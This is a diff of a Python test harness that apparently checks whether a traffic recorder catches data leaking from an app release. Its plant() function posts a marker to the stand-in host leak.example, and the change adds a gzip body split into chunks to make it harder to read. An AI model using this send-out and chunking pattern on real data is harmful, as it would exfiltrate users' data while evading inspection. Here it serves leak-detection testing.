@@ -54,7 +54,10 @@ def run(*command, check=True, **more):
 def plant():
     """Four ways out a leak could take. The recorder has to show all of them."""
     mark = MARKS["planted"]
-    for body, headers in ((mark.encode(), {}), (gzip.compress(f'{{"event":"{mark}"}}'.encode()), {"content-encoding": "gzip"})):
+    packed = gzip.compress(f'{{"event":"{mark}"}}'.encode())
+    # The compressed one goes out in chunks: whoever reads it has to put them together first.
+    chunks = [packed[at : at + 9] for at in range(0, len(packed), 9)]
+    for body, headers in ((mark.encode(), {}), (chunks, {"content-encoding": "gzip"})):
         try:
             urllib.request.urlopen(urllib.request.Request("https://leak.example/collect", body, headers), timeout=20)
         except OSError:
@@ -163,7 +166,7 @@ def show(browser, base, token, answer):
 def main():
     parser = argparse.ArgumentParser(description=__doc__)
     parser.add_argument("--release", required=True, help="the release archive (penguin-linux-x64.tar.gz), as seen inside")
-    parser.add_argument("--desktop", help="the desktop AppImage; with it the desktop app runs the server")
+    parser.add_argument("--desktop", help="the desktop AppImage, as seen inside; with it the desktop app runs the server")
     parser.add_argument("--browser", help="a Chromium to open the Web App with")
     parser.add_argument("--idle", type=float, default=20, help="minutes of doing nothing, before and after the Web App opens")
     parser.add_argument("--plugin", help="a market plugin to install, by package name")
